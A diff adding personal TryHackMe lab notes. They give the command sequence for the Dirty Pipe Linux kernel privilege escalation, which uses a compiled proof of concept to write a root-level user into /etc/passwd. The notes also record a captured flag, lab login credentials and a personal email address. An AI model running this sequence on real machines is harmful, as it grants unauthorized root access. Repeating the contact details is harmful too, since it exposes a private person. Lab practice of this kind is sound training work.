@@ -1,0 +1,19 @@
+-----------------------------------------------------------------------------------------------------------------
+Dirty Pipe CVE-2022-0847 ----------------------------------------------------------------------------------------
+------------------------------------------------------------------------------------------------------------------
+openssl passwd -6 --salt THM "TryHackMe123!"
+grep -b "games" /etc/passwd
+cp /etc/passwd /tmp/passwd
+cd Exploit/PoC/
+gcc poc.c -o exploit
+./exploit /etc/passwd 189  'muiri:$6$THM$eRD0Ur0SZuwDLSwf9Lb2vyC2T6/PtQUA/B0Ssm6/jsiBtpSvc6QLjhFF0XNM8odgfkxMnC4oczGuvEomrVR
+fz0:0:0::/root:/bin/bash                                                                                                                                        
+> '
+
+should've yielded muiri using "TryHackMe123!" to fetch root flag... Failing somehow...
+
+flag.txt contents (flag): THM{MmU4Zjg0NdjNjFiZWM5zjUyZGEyMzlm}
+-------------------------------------------------------------------------------------------------------------------------------
+Cyber Scotland 2021: -------------------------------------------------------------------------------------------
+(UserName, Password) = (theo: Inverkeithing)
+See YouTube Video Playlist "THM Writeups" user "@AvatarOfWoe903: mlpfanatic903@gmail.com" ...
